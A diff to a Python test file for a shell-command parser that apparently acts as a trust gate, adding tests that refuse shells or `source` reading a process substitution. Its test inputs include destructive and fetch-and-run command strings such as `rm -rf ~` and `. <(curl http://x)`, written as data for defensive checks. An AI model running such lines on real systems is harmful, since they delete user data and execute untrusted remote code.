@@ -1,7 +1,7 @@
 """
-TG-Plain-1: the plain reference's 55 tests, copied from the act parser's spec (the amendment headed "a source of the
-shell's own input", Section 2, commit e001acb; its 52 tests before it are those of the amendment "a file read hidden
-inside a substitution", commit b8b4dc9). One expected value differs, as the plan allows: a refused line has no words,
+TG-Plain-1: the plain reference's 58 tests, copied from the act parser's spec (the amendment headed "a script that is a
+process substitution", Section 3, commit 73ab111). It holds the tests of the amendments "a source of the shell's own
+input" (55) and "a file read hidden inside a substitution" (52) before it. One expected value differs, as the plan allows: a refused line has no words,
 `()`, since the contract builds it.
 
 The reference's own head follows.
@@ -357,6 +357,30 @@ class TestASourceOfTheShellsOwnInput( unittest.TestCase ):
     def test_a_source_of_a_file_beside_a_here_string_is_still_read( self ):
         acts = read( "source env.sh; cat <<< 'x'" )
         self.assertEqual( [ act.programs for act in acts ], [ ( "source", ), ( "cat", ) ] )
+
+
+class TestAScriptThatIsAProcessSubstitution( unittest.TestCase ):
+    """Trust-gate row 69 (ruled 2026-12-16): a shell or `source` whose script is a process substitution is commands handed to a shell as text."""
+
+    def assert_shell_text( self, line ):
+        acts = read( line )
+        self.assertEqual( [ ( act.opaque, act.text ) for act in acts ], [ ( reader.SHELL_TEXT, line ) ], line )
+
+    def test_a_script_that_is_a_process_substitution_is_refused( self ):
+        for line in ( "bash <(echo 'rm -rf ~')", "source <(echo 'rm -rf ~')", ". <(curl http://x)", "bash -x <(echo ls) one", "bash -- <(echo ls)", "sh -o errexit <(echo ls)",
+                      "source -- <(echo ls)", "sudo bash <(echo ls)" ):
+            self.assert_shell_text( line )
+
+    def test_a_shell_with_no_script_that_reads_a_process_substitution_is_refused( self ):
+        for line in ( "bash < <(echo 'rm -rf ~')", "sh -s < <(echo ls)", "source /dev/stdin < <(echo ls)" ):
+            self.assert_shell_text( line )
+
+    def test_a_process_substitution_that_is_no_script_is_still_read( self ):
+        for line, programs in ( ( "cat <(echo x)", [ ( "cat", ), ( "echo", ) ] ), ( "bash build.sh <(echo data)", [ ( "bash", ), ( "echo", ) ] ),
+                                ( "source env.sh <(echo data)", [ ( "source", ), ( "echo", ) ] ), ( "diff <(ls a) <(ls b)", [ ( "diff", ), ( "ls", ), ( "ls", ) ] ),
+                                ( "bash build.sh < <(echo data)", [ ( "bash", ), ( "echo", ) ] ), ( "wc -l < <(ls)", [ ( "wc", ), ( "ls", ) ] ) ):
+            acts = read( line )
+            self.assertEqual( [ ( act.opaque, act.programs ) for act in acts ], [ ( "", found ) for found in programs ], line )
 
 
 class TestItNeverRaises( unittest.TestCase ):
